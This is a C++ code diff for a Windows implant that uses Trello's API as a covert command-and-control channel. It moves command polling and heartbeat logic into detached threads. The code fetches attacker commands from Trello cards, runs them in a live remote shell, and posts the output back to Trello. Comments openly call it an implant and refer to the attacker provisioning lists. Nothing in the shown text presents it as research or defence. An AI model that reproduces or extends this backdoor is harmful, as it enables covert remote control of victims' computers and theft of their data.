@@ -285,11 +285,83 @@ std::string PostSystemConfig(const std::string& sysName,
     return "";   // failure
 }
 
+void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
+    std::cout << "[Thread] Command polling started.\n";
+    while (true) {
+        std::cout << "[*] Polling for commands on private list...\n";
+        std::string listPath = "/1/lists/" + cmdListId + "/cards?filter=open";
+        std::wstring wListPath = BuildPath(listPath);
+        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+
+        if (cardsJson.empty()) {
+            std::this_thread::sleep_for(std::chrono::seconds(5));
+            continue;
+        }
+
+        std::vector<std::string> cardIds   = JsonExtractArrayStrings(cardsJson, "id");
+        std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
+
+        if (!cardIds.empty()) {
+            std::string cmdId   = cardIds[0];
+            std::string command = cardNames[0];
+            std::cout << "[*] Command ID: " << cmdId << ", Name: " << command << std::endl;
+
+            if (command == "!session_start") {
+                if (!g_sessionActive) {
+                    if (StartSession())
+                        PostResults("!session_start", "Session started.", resListId);
+                    else
+                        PostResults("!session_start", "Failed to start session.", resListId);
+                } else {
+                    PostResults("!session_start", "Session already active.", resListId);
+                }
+                DeleteCommandCard(cmdId);
+            }
+            else if (command == "!session_stop") {
+                if (g_sessionActive) {
+                    StopSession();
+                    PostResults("!session_stop", "Session stopped.", resListId);
+                } else {
+                    PostResults("!session_stop", "No active session.", resListId);
+                }
+                DeleteCommandCard(cmdId);
+            }
+            else if (g_sessionActive) {
+                std::string result = FeedCommand(command);
+                DWORD exitCode;
+                if (!GetExitCodeProcess(g_hShellProcess, &exitCode) || exitCode != STILL_ACTIVE) {
+                    StopSession();
+                    result += "\n[Shell terminated unexpectedly]";
+                }
+                PostResults(command, result, resListId);
+                DeleteCommandCard(cmdId);
+            }
+        }
+
+        std::this_thread::sleep_for(std::chrono::seconds(5));
+    }
+}
+
+void HeartbeatLoop(const std::string& statusCardId) {
+    std::cout << "[Thread] Heartbeat started.\n";
+    while (true) {
+        // Update the card description with current Unix timestamp
+        std::string putPath = "/1/cards/" + statusCardId + "?key=" + API_KEY + "&token=" + TOKEN;
+        std::wstring wPutPath(putPath.begin(), putPath.end());
+        std::string putBody = "{\"desc\":\"" + std::to_string(std::time(nullptr)) + "\"}";
+        HttpPut(L"api.trello.com", wPutPath.c_str(), putBody);
+        std::cout << "[Heartbeat] Updated status card.\n";
+
+        // Wait 30 seconds before next heartbeat
+        std::this_thread::sleep_for(std::chrono::seconds(30));
+    }
+}
+
 // --- Main loop (modified) ---
 
 //int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 int main() {
-
+    
     std::string sysName  = GetSystemName();
     std::string userName = GetUserName();
     std::string pid      = GetPID();
@@ -339,7 +411,6 @@ int main() {
         std::cout << "[*] Waiting for attacker to provision lists...\n";
             Sleep(5000);   // check every 5 seconds
         }
-
     }
     std::string targetKey = sysName + "|" + userName + "|" + pid;
 
@@ -361,100 +432,20 @@ int main() {
             statusCardId = resp.substr(pos, end - pos);
         }
     }
-    // ------------------------------------------------------------
-    // Main command polling loop (using private command list)
-    // ------------------------------------------------------------
-    auto lastHeartbeat = std::chrono::steady_clock::now();
+    // --- Start worker threads ---
+    std::thread cmdThread(CommandPollingLoop, cmdListId, resListId);
+    std::thread heartbeatThread(HeartbeatLoop, statusCardId);
+
+    // Detach or join? If you detach, main() can exit and the threads keep running.
+    // For a long-running implant you can either join them or just let main() hang.
+    cmdThread.detach();
+    heartbeatThread.detach();
+
+    std::cout << "[+] Both threads running. Main thread will now wait indefinitely...\n";
+
+    // Keep the program alive. A simple infinite sleep works.
     while (true) {
-        std::cout << "[*] Polling for commands on private list...\n";
-        std::string listPath = "/1/lists/" + cmdListId + "/cards?filter=open";
-        std::wstring wListPath = BuildPath(listPath);
-        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-
-        // Heartbeat: update the status card every 30 seconds
-        auto now = std::chrono::steady_clock::now();
-        if (std::chrono::duration_cast<std::chrono::seconds>(now - lastHeartbeat).count() > 30) {
-            lastHeartbeat = now;
-
-            // Update the card description with current Unix timestamp
-            std::string putPath = "/1/cards/" + statusCardId + "?key=" + API_KEY + "&token=" + TOKEN;
-            std::wstring wPutPath(putPath.begin(), putPath.end());
-            std::string putBody = "{\"desc\":\"" + std::to_string(std::time(nullptr)) + "\"}";
-            HttpPut(L"api.trello.com", wPutPath.c_str(), putBody);
-            std::string desc = JsonExtractString(putBody, "desc");
-            std::cout << "[*] Heartbeat sent to status card." << desc << std::endl;
-        }
-        std::this_thread::sleep_for(std::chrono::seconds(5));
-    }
-
-    // Now we have cmdListId and resListId, we can start the interactive shell session
-
-    while (false) {  // Change to true for persistent polling
-        // Polling: The while (true) loop keeps the program running indefinitely.
-
-        // Fetching Tasks: Every iteration constructs an HTTP GET request to Trello's API to fetch open cards from the specified list (COMMANDS_LIST_ID).
-
-        // Error / Empty Check: If cardsJson returns empty (e.g., due to a network error or empty list), the application sleeps for 5 seconds using std::this_thread::sleep_for and restarts the loop.
-
-        std::cout << "[*] Polling for commands...\n";
-        std::string listPath = "/1/lists/" + cmdListId + "/cards?filter=open";
-        std::wstring wListPath = BuildPath(listPath);
-        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-        if (cardsJson.empty()) {
-            std::this_thread::sleep_for(std::chrono::seconds(5));
-            continue;
-        }
-
-        // Extraction: The program parses the returned JSON array to extract the ID of the card and its Name (which holds the text command to be executed).
-
-        // Queue Handling: It processes the first card in the list (cardIds[0] and cardNames[0]).
-
-        std::vector<std::string> cardIds   = JsonExtractArrayStrings(cardsJson, "id");
-        std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
-
-        if (!cardIds.empty()) {
-            std::cout << "[*] Command ID: " << cardIds[0] << std::endl;
-            std::string cmdId   = cardIds[0];
-            std::cout << "[*] Command Name: " << cardNames[0] << std::endl;
-            std::string command = cardNames[0];
-
-            // [NEW] Session control commands
-            if (command == "!session_start") {
-                if (!g_sessionActive) {
-                    if (StartSession()) {
-                        PostResults("!session_start", "Session started.", resListId);
-                    } else {
-                        PostResults("!session_start", "Failed to start session.", resListId);
-                    }
-                } else {
-                    PostResults("!session_start", "Session already active.", resListId);
-                }
-                DeleteCommandCard(cmdId);
-            }
-            else if (command == "!session_stop") {
-                if (g_sessionActive) {
-                    StopSession();
-                    PostResults("!session_stop", "Session stopped.", resListId);
-                } else {
-                    PostResults("!session_stop", "No active session.", resListId);
-                }
-                DeleteCommandCard(cmdId);
-            }
-            else if (g_sessionActive) {
-                // Feed command to the live shell
-                std::string result = FeedCommand(command);
-                // If the shell died unexpectedly, clean up
-                DWORD exitCode;
-                if (!GetExitCodeProcess(g_hShellProcess, &exitCode) || exitCode != STILL_ACTIVE) {
-                    StopSession();
-                    result += "\n[Shell terminated unexpectedly]";
-                }
-                PostResults(command, result, resListId);
-                DeleteCommandCard(cmdId);
-            }
-        }
-
-        std::this_thread::sleep_for(std::chrono::seconds(5));
+        std::this_thread::sleep_for(std::chrono::hours(24));
     }
     return 0;
 }
